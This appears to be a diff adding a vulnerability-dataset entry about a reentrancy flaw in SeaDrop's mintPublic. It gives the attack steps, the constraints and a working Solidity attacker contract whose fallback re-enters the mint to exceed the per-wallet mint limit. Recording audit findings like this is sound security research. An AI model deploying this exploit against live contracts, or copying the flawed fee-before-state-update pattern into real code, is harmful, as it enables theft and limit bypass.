@@ -1,0 +1,61 @@
+{
+  "entry_id": "reentrancy/cross_contract_reentrancy#6837",
+  "category": "reentrancy",
+  "subcategory": "cross_contract_reentrancy",
+  "vulnerability_pattern": "Reentrancy in fee payment distribution circumventing per-account minting limits",
+  "exploit_instance": {
+    "protocol": "SeaDrop",
+    "loss": "Bypass of maxMintsPerWallet restriction allowing unlimited token minting per wallet",
+    "date": "Not specified",
+    "severity": "HIGH",
+    "entry_function": "mintPublic",
+    "steps": [
+      "Attacker deploys malicious contract implementing payable fallback that re-invokes mintPublic",
+      "Attacker calls mintPublic with quantity=1 specifying malicious contract as feeRecipient",
+      "Contract validates quantity against maxMintsPerWallet limit before external fee transfer",
+      "Fee transfer via external call triggers malicious fallback before mint count state update",
+      "Fallback re-enters mintPublic which validates against unupdated state allowing additional mints",
+      "Reentrancy repeats until gas exhaustion or attacker stops, exceeding the mint limit"
+    ],
+    "code_snippet": "contract MaliciousRecipient {\n    bool public startAttack;\n    address public token;\n    SeaDrop public seaDrop;\n\n    fallback() external payable {\n        if (startAttack) {\n            startAttack = false;\n            seaDrop.mintPublic{value: 1 ether}({\n                nftContract: token,\n                feeRecipient: address(this),\n                minterIfNotPayer: address(this),\n                quantity: 1\n            });\n        }\n    }\n\n    function attack(SeaDrop _seaDrop, address _token) external payable {\n        token = _token;\n        seaDrop = _seaDrop;\n        startAttack = true;\n        _seaDrop.mintPublic{value: 1 ether}({\n            nftContract: _token,\n            feeRecipient: address(this),\n            minterIfNotPayer: address(this),\n            quantity: 1\n        });\n    }\n}"
+  },
+  "constraints": [
+    {
+      "type": "STATE",
+      "condition": "Mint count state is updated after external ETH transfer to fee recipient",
+      "required": true,
+      "inferred": true
+    },
+    {
+      "type": "ACCESS",
+      "condition": "Attacker can set themselves as feeRecipient or restrictFeeRecipients parameter is false",
+      "required": false,
+      "inferred": false
+    },
+    {
+      "type": "ECONOMIC",
+      "condition": "Attacker possesses sufficient ETH to pay mint fees for all desired reentrant calls",
+      "required": true,
+      "inferred": false
+    }
+  ],
+  "reasoning_trace": [
+    "Entry function mintPublic validates mint quantity via _checkMintQuantity against maxMintsPerWallet storage",
+    "Function proceeds to disperse fees via low-level ETH transfer to feeRecipient before updating minter's mint count",
+    "Malicious feeRecipient implements reentrant receive/fallback function that recursively calls mintPublic",
+    "Reentrant call executes _checkMintQuantity against uncommitted state where previous mints are not yet recorded",
+    "Validation passes repeatedly allowing the attacker to mint unlimited tokens beyond the intended per-wallet limit"
+  ],
+  "metadata": {
+    "solodit_id": "6837",
+    "source_link": "https://github.com/spearbit/portfolio/blob/master/pdfs/Seadrop-Spearbit-Security-Review.pdf",
+    "quality_score": 5,
+    "tags": [
+      "Bypass limit",
+      "Reentrancy"
+    ],
+    "ingested_at": "2026-02-19T02:36:54.389982+00:00",
+    "title": "Reentrancy of fee payment can be used to circumvent max mints per wallet check",
+    "impact": "HIGH"
+  }
+}
